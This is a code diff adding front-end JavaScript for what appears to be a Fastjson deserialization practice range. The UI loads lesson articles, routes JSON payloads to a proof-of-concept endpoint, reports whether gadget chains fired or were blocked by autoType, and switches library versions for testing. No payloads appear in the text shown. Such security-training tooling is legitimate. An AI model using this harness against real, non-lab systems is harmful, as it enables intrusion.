+  'bcel-class-bypass':'/api/bcel',
+  'mybatis-bcel':'/api/bcel',
+  'detection-defense':'/api/raw',
+  'version-matrix':'/api/parse'
+};
+function endpointForArticle(d){
+  if(!d)return '/api/parse';
+  if(d.endpoint)return d.endpoint;
+  if(ARTICLE_ENDPOINT[d.id])return ARTICLE_ENDPOINT[d.id];
+  return '/api/parse';
+}
+/* 把文章里第一个 JSON 代码块同步到右侧专家模式输入框 */
+function firstJsonBlock(){
+  var blocks=q('article')?q('article').querySelectorAll('.codeblock'):[];
+  for(var i=0;i<blocks.length;i++){
+    var lang=(blocks[i].querySelector('.lang')||{}).textContent||'';
+    var pre=blocks[i].querySelector('pre');
+    var txt=pre?pre.textContent:'';
+    var t=txt.trim();
+    if(/json/i.test(lang)||t.charAt(0)==='{'||t.charAt(0)==='[')return txt;
+  }
+  return '';
+}
+/* 统一 JSON 格式化：合法 JSON 输出 2 空格缩进；非法（报错探测类）原样保留 */
+function formatJsonText(text){
+  var t=(text==null?'':String(text)).trim();
+  if(!t||(t.charAt(0)!=='{'&&t.charAt(0)!=='['))return text;
+  try{
+    return JSON.stringify(JSON.parse(t),null,2);
+  }catch(e){
+    return text; // 故意畸形的探测 payload / 含占位符的片段，保持原样
+  }
+}
+function fillExpertPayload(text){
+  var ta=q('expertPayload');
+  if(!ta)return;
+  var formatted=formatJsonText(text);
+  ta.value=formatted;
+  ta.scrollTop=0;
+}
+function syncPayloadToExpert(text){
+  var t=(text||'').trim();
+  if(!t||(t.charAt(0)!=='{'&&t.charAt(0)!=='['))return false;
+  if(!q('expertPayload'))return false;
+  fillExpertPayload(text);
+  return true;
+}
+function applyEndpointForArticle(d){
+  var ep=endpointForArticle(d);
+  var sel=q('expertEndpoint');
+  if(sel){
+    var found=false;
+    Array.prototype.forEach.call(sel.options,function(o){if(o.value===ep)found=true;});
+    if(found){sel.value=ep;if(window.refreshSelectSkins)refreshSelectSkins();}
+  }
+  var payload=firstJsonBlock();
+  if(payload)fillExpertPayload(payload);
+  var st=q('expertStatus');
+  if(st)st.textContent='端点已匹配 '+ep+(payload?' · Payload 已同步':'');
+}
+var ARTICLE_CACHE={};
+function renderArticle(d){
+  var id=d.id;
+  CURRENT=d;CHAIN=d.chain||null;markActive(id);
+  var html='<div class="learnbar"><button class="btn'+(isLearned(d.id)?' primary':'')+'" id="learnToggleBtn" onclick="markLearned(\''+esc(d.id)+'\')">'+(isLearned(d.id)?'已学':'未学')+'</button>'+(d.businessField?'<button class="btn" onclick="gotoBusinessField()">去业务页面注入</button>':'')+'</div>'
+    + availabilityBar(d)
+    +'<div class="meta"><span class="m">适用 '+(esc(resolveAffected(d)))+'</span><span class="m">难度 '+(esc(d.difficulty||'-'))+'</span><span class="m">场景 '+(esc(d.scenario||'-'))+'</span>'+(d.businessField?'<span class="m">业务字段 '+esc(d.businessField)+'</span>':'')+'</div>'
+    + (d.id==='dep-detect'?injectDepTool(d.html||''):(d.html||''));
+  if(CHAIN) html='<button class="chainbtn" onclick="openChain()">🔗 查看调用链</button>'+html;
+  q('article').innerHTML=html;q('article').scrollTop=0;decorateCodeBlocks();applyEndpointForArticle(d);if(window.mountDepTool)window.mountDepTool();
+  var hint=document.querySelector('.bizhint');
+  if(hint){hint.textContent=d.businessField?('业务场景：在「个人中心 → '+d.businessField+'」或「订单查询」中编辑该字段练习注入；本区域就是普通网站，不是测试面板。'):'业务场景：这里是真实的商城页面（可登录、看商品、进个人中心改偏好）。';}
+}
+/* 原样复刻 1.0.0：文章已在初始化时全部加载到 ARTICLE_CACHE，切换标签只是本地渲染 */
+function loadArticle(id){
+  var d=ARTICLE_CACHE[id];
+  if(!d){showToast('文章加载中，请稍候…');return;}
+  renderArticle(d);
+}
+/* chain viewer */
+function openChain(){if(!CHAIN){return;}q('chainMask').classList.add('show');renderChainTree();q('chainTitle').textContent=CURRENT?CURRENT.title:'';}
+function closeChain(){q('chainMask').classList.remove('show');}
+function renderChainTree(){
+  var nodes=CHAIN.nodes||[];var byLayer={};nodes.forEach(function(n){var l=n.layer||0;(byLayer[l]=byLayer[l]||[]).push(n);});
+  var keys=Object.keys(byLayer).sort(function(a,b){return a-b;});var h='';
+  keys.forEach(function(k){h+='<div class="clay">L'+k+'</div>';byLayer[k].forEach(function(n){h+='<div class="cnode'+(n.type==='sink'?' sink':'')+'" data-id="'+esc(n.id)+'"><b>'+esc(n.title||n.id)+'</b>'+esc(n.className||'')+'.'+esc(n.method||'')+'</div>';});});
+  q('chainTree').innerHTML=h;
+  Array.prototype.forEach.call(q('chainTree').children,function(el){if(el.classList.contains('clay'))return;el.onclick=function(){showNode(el.getAttribute('data-id'));};});
+  if(nodes.length)showNode(nodes[0].id);
+}
+/* ===== Java 源码高亮（轻量词法着色，不改动文本） ===== */
+var JAVA_KEYWORDS=('abstract assert boolean break byte case catch char class const continue default do double else enum '+
+  'extends final finally float for goto if implements import instanceof int interface long native new package private '+
+  'protected public return short static strictfp super switch synchronized this throw throws transient try void volatile while '+
+  'true false null var record yield').split(' ');
+var JAVA_KEY_SET={};JAVA_KEYWORDS.forEach(function(k){JAVA_KEY_SET[k]=1;});
+function highlightJava(src){
+  var out='';var i=0;var n=src.length;
+  function escHtml(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+  while(i<n){
+    var c=src.charAt(i);
+    // 行注释
+    if(c==='/'&&src.charAt(i+1)==='/'){var e=src.indexOf('\n',i);if(e<0)e=n;out+='<span class="jcmt">'+escHtml(src.slice(i,e))+'</span>';i=e;continue;}
+    // 块注释
+    if(c==='/'&&src.charAt(i+1)==='*'){var e2=src.indexOf('*/',i+2);e2=e2<0?n:e2+2;out+='<span class="jcmt">'+escHtml(src.slice(i,e2))+'</span>';i=e2;continue;}
+    // 字符串
+    if(c==='"'||c==="'"){var q=c;var j=i+1;while(j<n){var d=src.charAt(j);if(d==='\\'){j+=2;continue;}if(d===q){j++;break;}if(d==='\n')break;j++;}
+      out+='<span class="jstr">'+escHtml(src.slice(i,j))+'</span>';i=j;continue;}
+    // 注解
+    if(c==='@'&&/[A-Za-z]/.test(src.charAt(i+1))){var m=/^@[A-Za-z_][A-Za-z0-9_.]*/.exec(src.slice(i));if(m){out+='<span class="jann">'+escHtml(m[0])+'</span>';i+=m[0].length;continue;}}
+    // 数字
+    if(/[0-9]/.test(c)){var m2=/^[0-9][0-9A-Za-z_.]*/.exec(src.slice(i));if(m2){out+='<span class="jnum">'+escHtml(m2[0])+'</span>';i+=m2[0].length;continue;}}
+    // 标识符
+    if(/[A-Za-z_$]/.test(c)){var m3=/^[A-Za-z_$][A-Za-z0-9_$]*/.exec(src.slice(i));var word=m3[0];var after=src.charAt(i+word.length);
+      if(JAVA_KEY_SET[word]===1){out+='<span class="jkw">'+word+'</span>';}
+      else if(after==='('){out+='<span class="jmth">'+word+'</span>';}
+      else if(/^[A-Z]/.test(word)){out+='<span class="jtype">'+word+'</span>';}
+      else {out+=word;}
+      i+=word.length;continue;}
+    out+=escHtml(c);i++;
+  }
+  return out;
+}
+/* 生成与 md 代码块同款的代码块（含语言标签 + 复制按钮） */
+function codeBlockHtml(code,lang,title){
+  var id='cb'+Math.random().toString(36).slice(2,8);
+  var h='<div class="codeblock"><span class="lang">'+esc(lang||'code')+'</span>'
+    +'<span class="copycode" onclick="copyCodeBlock(\''+id+'\',this)">复制</span>'
+    +'<pre id="'+id+'"><code>'+highlightJava(code||'')+'</code></pre></div>';
+  if(title)h+='<div class="srcnote">'+esc(title)+'</div>';
+  return h;
+}
+function copyCodeBlock(id,el){
+  var p=document.getElementById(id);if(!p)return;
+  var txt=p.textContent||'';copyText(txt);
+  var synced=syncPayloadToExpert(txt);
+  el.textContent=synced?'已同步':'已复制';
+  setTimeout(function(){el.textContent='复制';},1400);
+}
+function showNode(id){
+  var nodes=CHAIN.nodes||[];var n=null;nodes.forEach(function(x){if(x.id===id)n=x;});
+  if(!n)return;
+  Array.prototype.forEach.call(q('chainTree').querySelectorAll('.cnode'),function(e){e.classList.toggle('active',e.getAttribute('data-id')===id);});
+  var params=n.params||[];var pt='';
+  if(params.length){pt='<table><tr><th>参数</th><th>值/来源</th><th>说明</th></tr>'+params.map(function(p){return '<tr><td><code>'+esc(p.name)+'</code></td><td>'+esc(p.value)+'</td><td>'+esc(p.desc)+'</td></tr>';}).join('')+'</table>';}
+  var notes=n.versionNotes?('<div class="desc"><b>版本差异：</b>'+esc(JSON.stringify(n.versionNotes))+'</div>'):'';
+  // 关键代码优先展示（教学片段，带 Java 高亮）
+  var keyCode=codeBlockHtml(n.code||'// 该节点暂无关键代码片段','JAVA','关键代码：'+((n.className||'')+'#'+(n.method||'')));
+  // 完整源码为次要入口（CFR 反编译的真实 Java 源码）
+  var srcBtn=n.sourceAvailable?('<div style="margin:8px 0 4px"><button class="btn" onclick="loadRealSource(\''+esc(n.className||'')+'\')">查看该类完整 Java 源码</button><span class="srcnote" style="margin-left:8px">（CFR 反编译的真实 Java 源码，非字节码）</span></div><div id="realSourceBox" style="display:none"></div>')
+    :'<div class="srcnote" style="margin-top:8px">该类的完整源码未预抽取；本节点的关键代码已在上方展示。</div>';
+  q('chainDetail').innerHTML='<div class="crumb">'+esc(n.className||'')+'#'+esc(n.method||'')+'  ▸ L'+esc(n.layer)+'</div>'
+    +keyCode+pt
+    +'<div class="desc">'+esc(n.desc||n.description||'')+'</div>'+notes+srcBtn;
+}
+/* modes + expert */
+function copyText(t){if(navigator.clipboard&&navigator.clipboard.writeText){navigator.clipboard.writeText(t).catch(function(){fallbackCopy(t);});}else{fallbackCopy(t);}}
+function fallbackCopy(t){var ta=document.createElement('textarea');ta.value=t;document.body.appendChild(ta);ta.select();try{document.execCommand('copy');}catch(e){}document.body.removeChild(ta);}
+function decorateCodeBlocks(){Array.prototype.forEach.call(q('article').querySelectorAll('.codeblock'),function(b){if(b.querySelector('.copycode'))return;var pre=b.querySelector('pre');var s=document.createElement('span');s.className='copycode';s.textContent='复制';s.title='复制并同步到右侧专家模式输入框';s.onclick=function(){var txt=pre?pre.textContent:'';copyText(txt);var synced=syncPayloadToExpert(txt);s.textContent=synced?'已同步':'已复制';setTimeout(function(){s.textContent='复制';},1400);};b.appendChild(s);});}
+function loadRealSource(cn){
+  var box=document.getElementById('realSourceBox');if(!box)return;
+  box.style.display='block';box.innerHTML='<div class="srcnote">加载中…</div>';
+  fetch('/api/knowledge/source?className='+encodeURIComponent(cn),{cache:'no-store'}).then(function(r){return r.text();}).then(function(t){
+    box.innerHTML=codeBlockHtml(t,'JAVA','完整源码：'+cn);
+  }).catch(function(e){box.innerHTML='<div class="srcnote">加载失败：'+esc(e.message)+'</div>';});
+}
+function openBizWindow(){var f=document.getElementById('bizFrame');var url=f&&f.src?f.src:'/app/shop';window.open(url,'_blank');}
+function syncBizThemeNow(){syncBizTheme(document.body.classList.contains('dark')?'dark':'light');}
+function gotoBusinessField(){if(!CURRENT||!CURRENT.businessField)return;setMode('business');var f=document.getElementById('bizFrame');var field=CURRENT.businessField;var url=(field==='orderParams')?('/app/profile?focus=orderParams'):('/app/profile?focus='+encodeURIComponent(field));f.src=url;}
+function setMode(m){var b=m==='business';if(b)setTimeout(syncBizThemeNow,80);q('tabBusiness').classList.toggle('active',b);q('tabExpert').classList.toggle('active',!b);q('viewBusiness').classList.toggle('active',b);q('viewExpert').classList.toggle('active',!b);}
+function sendExpert(){
+  var ep=q('expertEndpoint').value,payload=q('expertPayload').value;
+  if(!payload||!payload.trim()){q('expertStatus').textContent='payload 为空';return;}
+  q('expertStatus').textContent='发送中…';q('expertVerify').innerHTML='';
+  var expected=q('expertExpected')?q('expertExpected').value:'';
+  fetch('/api/poc/run',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({scenarioId:'expert',endpoint:ep,payload:payload,expected:expected})})
+   .then(function(r){return r.json();}).then(function(rec){
+     var v=rec.verdict||{};var state=v.state||'failed';
+     q('expertStatus').textContent='完成（HTTP '+rec.parseStatus+'）';
+     var badge=state==='success'?'<span class="compat-note ok">✅ 判定成功</span>'
+       :(state==='chain'?'<span class="compat-note chain">🔗 链已触发（缺外部依赖/落地）</span>'
+       :(state==='blocked'?'<span class="compat-note no">⛔ 被 autoType 拦截（版本不符）</span>'
+       :'<span class="compat-note no">⚠ 未触发</span>'));
+     var checks=(v.checks||[]).map(function(c){return '<span class="meta-item">'+(c.ok?'✓':'✗')+' '+esc(c.name)+': '+esc(c.detail)+'</span>';}).join(' ');
+     q('expertVerify').innerHTML='<div style="margin:6px 0">'+badge+' <span style="font-size:11px;color:var(--muted)">'+esc(rec.rid||'')+' · 期望 '+esc(v.expected||'auto')+'</span></div>'
+       +'<div style="font-size:11px;line-height:1.7;color:var(--text)">'+esc(v.reason||'')+'</div>'
+       +'<div style="margin-top:6px">'+checks+'</div>';
+     q('expertResult').textContent='响应（HTTP '+rec.parseStatus+'）：\n'+formatJsonText(rec.parseResult||'')+'\n\n产物：'+JSON.stringify(rec.artifacts||[],null,2)+'\n证据：'+JSON.stringify(rec.evidence||[],null,2);
+   }).catch(function(e){q('expertStatus').textContent='失败';q('expertResult').textContent='请求失败：'+e.message;});
+}
+/* theme + splitter */
+/* 主题：完全复用原型的 applyTheme/toggleTheme 语义（fastjsonUiTheme + theme-light 反向映射到 dark 类） */
+function applyTheme(theme){
+  var value=theme==='dark'?'dark':'light';
+  document.body.classList.toggle('dark',value==='dark');
+  var btn=document.getElementById('themeToggleBtn');
+  if(btn){btn.textContent=value==='dark'?'☀':'☾';btn.title=value==='dark'?'切换到白天模式':'切换到夜晚模式';btn.setAttribute('aria-label',btn.title);}
+  try{localStorage.setItem('fastjsonUiTheme',value)}catch(e){}
+}
+function toggleTheme(){var next=document.body.classList.contains('dark')?'light':'dark';applyTheme(next);syncBizTheme(next);}
+/* 把主题同步给业务站点 iframe */
+function syncBizTheme(theme){var f=document.getElementById('bizFrame');if(f&&f.contentWindow){try{f.contentWindow.postMessage({type:'fj-theme',theme:theme},'*');}catch(e){}}}
+try{applyTheme(localStorage.getItem('fastjsonUiTheme')||'light')}catch(e){applyTheme('light')}
+function setRuntimeStatus(message,isError){var el=q('runtimeStatus');if(!el)return;el.textContent=message||'';el.classList.toggle('err',!!isError);}
+/* ===== 原型自定义下拉皮肤（完整复用 1.0.0 的 select-skin 实现） ===== */
+var selectSkins=new Map(),activeSelectSkin=null,selectFlyout=null;
+function ensureSelectFlyout(){
+  if(selectFlyout)return selectFlyout;
+  selectFlyout=document.createElement('div');selectFlyout.className='select-flyout';document.body.appendChild(selectFlyout);
+  document.addEventListener('click',function(e){if(activeSelectSkin&&!activeSelectSkin.wrap.contains(e.target)&&!selectFlyout.contains(e.target))closeSelectSkin()});
+  document.addEventListener('keydown',function(e){if(e.key==='Escape'&&activeSelectSkin){e.preventDefault();closeSelectSkin()}});
+  window.addEventListener('resize',function(){if(activeSelectSkin)positionSelectFlyout(activeSelectSkin)});
+  window.addEventListener('scroll',function(){if(activeSelectSkin)requestAnimationFrame(function(){if(activeSelectSkin)positionSelectFlyout(activeSelectSkin)})},true);
+  return selectFlyout;
+}
+function selectSkinText(sel){var opt=sel&&sel.selectedOptions&&sel.selectedOptions[0];return opt?(opt.textContent||opt.value):(sel&&sel.options&&sel.options[0]?(sel.options[0].textContent||sel.options[0].value):'')}
+function refreshSelectSkin(sel){var skin=selectSkins.get(sel);if(!skin)return;skin.btn.textContent=selectSkinText(sel)||'请选择';skin.btn.title=skin.btn.textContent;skin.btn.disabled=!!sel.disabled;if(activeSelectSkin&&activeSelectSkin.sel===sel)buildSelectFlyout(skin)}
+function refreshSelectSkins(){selectSkins.forEach(function(_,sel){refreshSelectSkin(sel)})}
+function closeSelectSkin(){if(activeSelectSkin){activeSelectSkin.wrap.classList.remove('open');activeSelectSkin.btn.setAttribute('aria-expanded','false');activeSelectSkin=null}if(selectFlyout){selectFlyout.classList.remove('open');selectFlyout.innerHTML=''}}
+function positionSelectFlyout(skin){var menu=ensureSelectFlyout(),r=skin.btn.getBoundingClientRect(),gap=6;
+  menu.style.minWidth=Math.max(r.width,180)+'px';
+  menu.style.left=Math.max(8,Math.min(r.left,window.innerWidth-r.width-8))+'px';
+  var top=r.bottom+gap;menu.style.maxHeight=Math.min(280,window.innerHeight-24)+'px';
+  if(top+Math.min(menu.scrollHeight||280,280)>window.innerHeight-8)top=Math.max(8,r.top-gap-Math.min(menu.scrollHeight||280,280));
+  menu.style.top=top+'px'}
+function buildSelectFlyout(skin){var menu=ensureSelectFlyout(),sel=skin.sel;menu.innerHTML='';
+  Array.prototype.forEach.call(sel.options,function(opt){
+    var item=document.createElement('button');item.type='button';
+    item.className='select-option'+(opt.selected?' active':'')+(opt.disabled?' disabled':'');
+    item.textContent=opt.textContent||opt.value;item.title=item.textContent;item.disabled=!!opt.disabled;
+    item.addEventListener('click',function(){if(opt.disabled)return;sel.value=opt.value;refreshSelectSkin(sel);sel.dispatchEvent(new Event('change',{bubbles:true}));closeSelectSkin()});
+    menu.appendChild(item);
+  });
+  positionSelectFlyout(skin)}
+function openSelectSkin(skin){if(skin.sel.disabled)return;if(activeSelectSkin&&activeSelectSkin!==skin)closeSelectSkin();
+  activeSelectSkin=skin;skin.wrap.classList.add('open');skin.btn.setAttribute('aria-expanded','true');
+  buildSelectFlyout(skin);requestAnimationFrame(function(){ensureSelectFlyout().classList.add('open')})}
+function toggleSelectSkin(skin){if(activeSelectSkin===skin)closeSelectSkin();else openSelectSkin(skin)}
+function enhanceSelect(sel){
+  if(!sel||sel.tagName!=='SELECT')return;
+  if(selectSkins.has(sel)){refreshSelectSkin(sel);return}
+  var wrap=document.createElement('span');wrap.className='select-skin';
+  var btn=document.createElement('button');btn.type='button';btn.className='select-skin-button';
+  btn.setAttribute('aria-haspopup','listbox');btn.setAttribute('aria-expanded','false');
+  btn.textContent=selectSkinText(sel)||'请选择';btn.title=btn.textContent;
+  sel.parentNode.insertBefore(wrap,sel);wrap.appendChild(sel);wrap.appendChild(btn);
+  sel.classList.add('select-native-hidden');sel.tabIndex=-1;
+  var skin={sel:sel,wrap:wrap,btn:btn};selectSkins.set(sel,skin);
+  btn.addEventListener('click',function(e){e.preventDefault();e.stopPropagation();toggleSelectSkin(skin)});
+  btn.addEventListener('keydown',function(e){if(e.key==='Enter'||e.key===' '||e.key==='ArrowDown'){e.preventDefault();openSelectSkin(skin)}});
+  sel.addEventListener('change',function(){refreshSelectSkin(sel)});
+  refreshSelectSkin(sel);
+}
+function enhanceSelects(){document.querySelectorAll('.runtime-switch select, .expert select').forEach(enhanceSelect);refreshSelectSkins()}
+function showToast(msg){var t=q('toast');if(!t)return;t.textContent=msg;t.classList.add('show');clearTimeout(window.__toastT);window.__toastT=setTimeout(function(){t.classList.remove('show');},2200);}
+function shortMavenRepoPath(repo){if(!repo)return '';var n=String(repo).replace(/\\/g,'/');var i=n.indexOf('poc-temp/maven-repo');return i>=0?'poc-temp/maven-repo':n.split('/').slice(-2).join('/');}
+function sameVersion(a,b){return String(a||'').replace(/(?:\.0)+$/,'')===String(b||'').replace(/(?:\.0)+$/,'');}
+function fillSelect(id,items,valueKey,labelKey,current,short){
+  var s=q(id);if(!s)return;
+  s.innerHTML=items.map(function(x){var v=x[valueKey];var full=x[labelKey]||v;var text=short?short(x,full):full;
+    return '<option value="'+esc(v)+'" title="'+esc(full)+'">'+esc(text)+'</option>';}).join('');
+  if(current){var found=false;Array.prototype.forEach.call(s.options,function(o){if(o.value===String(current))found=true;});
+    if(!found){var o=document.createElement('option');o.value=current;o.textContent=current;s.appendChild(o);}
+    s.value=String(current);}
+  refreshSelectSkins();}
+function loadRuntime(){fetch('/api/runtime/list',{cache:'no-store'}).then(function(r){return r.json();}).then(function(d){
+  // 无论是否允许切换，先把当前组合回填到下拉框，避免"请选择"空白
+  fillSelect('rtJdk',d.jdks||[],'id','label',d.currentJavaId||(d.jdks&&d.jdks[0]&&d.jdks[0].id),function(x,f){return f;});
+  fillSelect('rtFastjson',d.fastjsonVersions||[],'version','label',d.currentFastjsonVersion||d.fastjsonVersion,function(x,f){return x.version;});
+  fillSelect('rtCio',d.commonsIoVersions||[],'version','label',d.currentCommonsIoVersion||d.commonsIoVersion,function(x,f){return 'CIO '+x.version;});
+  fillSelect('rtMysql',d.mysqlVersions||[],'version','label',d.currentMysqlVersion||d.mysqlVersion,function(x,f){return 'MySQL '+x.version;});
+  window.RT_OPTIONS=d.runtimes||[];
+  window.RT_SWITCH_AVAILABLE=d.switchAvailable!==false;
+  window.RT_MATRIX_VERSIONS=d.matrixVersions||[];
+  enhanceSelects();
+  if(!d.switchEnabled){
+    setRuntimeStatus('disabled',true);
+    var btn=q('rtBtn'); if(btn) btn.disabled=true;
+    ['rtJdk','rtFastjson','rtCio','rtMysql'].forEach(function(id){var s=q(id); if(s) s.disabled=true;});
+    return;
+  }
+  if(d.switchAvailable===false){
+    setRuntimeStatus('缺少版本矩阵与 Maven，无法切换',true);
+    var b2=q('rtBtn'); if(b2){b2.disabled=true;b2.title='部署 runtimes/fastjson-<ver>.jar 版本矩阵后可切换';}
+  }
+  setRuntimeStatus('pid '+(d.pid||'?'));
+}).catch(function(e){setRuntimeStatus('runtime api failed',true);var b=q('rtBtn');if(b)b.disabled=true;});}
+/* ===== 切换逻辑：原样移植自 1.0.0 login.html（不刷新、无遮罩、2s 轮询） ===== */
+function loadInfo(){return fetch('/api/range/version',{cache:'no-store'}).then(function(r){return r.json();}).then(function(d){applyInfo(d);return d;});}
+/* 对齐 1.0.0 的 applyInfo：每次探活都刷新头部版本显示，切换完成后徽标才会跟着变 */
+function applyInfo(d){
+  if(!d)return;
+  RUNTIME.fastjsonVersion=d.fastjsonLibraryVersion||d.fastjsonVersion||'';
+  RUNTIME.jdkVersion=d.jdkVersion||'';
+  RUNTIME.commonsIoVersion=d.commonsIoLibraryVersion||d.commonsIoVersion||'';
+  RUNTIME.mysqlVersion=d.mysqlLibraryVersion||d.mysqlVersion||'';
+  RUNTIME.pid=d.pid||'';
+  var rv=q('rangeVersion');
+  if(rv)rv.textContent='Range '+(d.fastjsonVersion||d.rangeVersion||'?');
+  if(q('footerRuntime'))q('footerRuntime').textContent='JDK '+(d.jdkVersion||'?')+' · Fastjson '+(d.fastjsonVersion||'?')+' · Commons-IO '+(d.commonsIoVersion||'?')+' · Range '+(d.fastjsonVersion||d.rangeVersion||'?')+' · '+(d.buildTime||'—');
+}
+function infoMatchesRuntime(d,opt){
+  var cioOk=!opt.commonsIoVersion||sameVersion(d.commonsIoVersion||d.currentCommonsIoVersion,opt.commonsIoVersion);
+  var mysqlOk=!opt.mysqlVersion||sameVersion(d.mysqlVersion||d.currentMysqlVersion,opt.mysqlVersion);
+  return d&&opt&&sameVersion(d.fastjsonVersion,opt.fastjsonVersion)&&cioOk&&mysqlOk;
+}
+function selectedRuntime(){
+  var jdk=q('rtJdk').value,fj=q('rtFastjson').value,cio=q('rtCio').value,mysql=q('rtMysql')?q('rtMysql').value:'';
+  var list=window.RT_OPTIONS||[];
+  return list.filter(function(o){return o.javaId===jdk&&o.fastjsonVersion===fj&&sameVersion(o.commonsIoVersion,cio)&&(!mysql||sameVersion(o.mysqlVersion,mysql));})[0]||null;
+}
+function switchRuntime(){
+  var target=selectedRuntime();var btn=q('rtBtn');
+  if(!target){setRuntimeStatus('unknown combination',true);return;}
+  if(btn){btn.textContent='switching';btn.classList.add('loading');}
+  setRuntimeStatus('restarting...');
+  fetch('/api/runtime/switch',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({javaId:target.javaId,fastjsonVersion:target.fastjsonVersion,commonsIoVersion:target.commonsIoVersion,mysqlVersion:target.mysqlVersion||''})})
+    .then(function(r){return r.json();})
+    .then(function(d){if(!d.success)throw new Error(d.message||'switch failed');waitForRuntime(target);})
+    .catch(function(e){setRuntimeStatus(e.message||'switch failed',true);if(btn){btn.textContent='切换';btn.classList.remove('loading');}});
+}
+function waitForRuntime(target){
+  var btn=q('rtBtn');var start=Date.now();
+  function poll(){
+    loadInfo().then(function(d){
+      if(infoMatchesRuntime(d,target)){setRuntimeStatus('pid '+(d.pid||'?'));loadRuntime();refreshVersionStates();if(btn){btn.textContent='切换';btn.classList.remove('loading');}showToast('运行时已切换到 '+(target.label||target.id));return;}
+      if(Date.now()-start>120000)throw new Error('等待超时，请查看 poc-temp/runtime-switch/current.log');
+      setTimeout(poll,2000);
+    }).catch(function(){
+      if(Date.now()-start>120000){setRuntimeStatus('等待超时',true);if(btn){btn.textContent='切换';btn.classList.remove('loading');}return;}
+      setTimeout(poll,2000);
+    });
+  }
+  setTimeout(poll,2500);
+}
+function showSwitchLog(){loadInfo().then(function(d){q('expertResult').textContent='runtime: '+JSON.stringify(d,null,2);setMode('expert');}).catch(function(e){setRuntimeStatus('日志读取失败：'+e.message,true);});}
+(function(){var split=q('split'),left=q('leftPane'),g=q('gutter'),drag=false;function move(e){if(!drag)return;var r=split.getBoundingClientRect();var ratio=(e.clientX-r.left)/r.width;ratio=Math.max(.3,Math.min(.75,ratio));left.style.flex='0 0 '+(ratio*100)+'%';}g.addEventListener('mousedown',function(e){drag=true;e.preventDefault();});document.addEventListener('mousemove',move);document.addEventListener('mouseup',function(){drag=false;});})();
+restoreExpertDoc();try{applyTheme(localStorage.getItem('fastjsonUiTheme')||'light')}catch(e){}loadVersion();loadList();loadRuntime();loadSessionUsage();enhanceSelects();
+</script>
+<script src="/range/dep-tool.js"></script>
+<script src="/range/wallpaper-fx.js"></script>
+</body>
+</html>
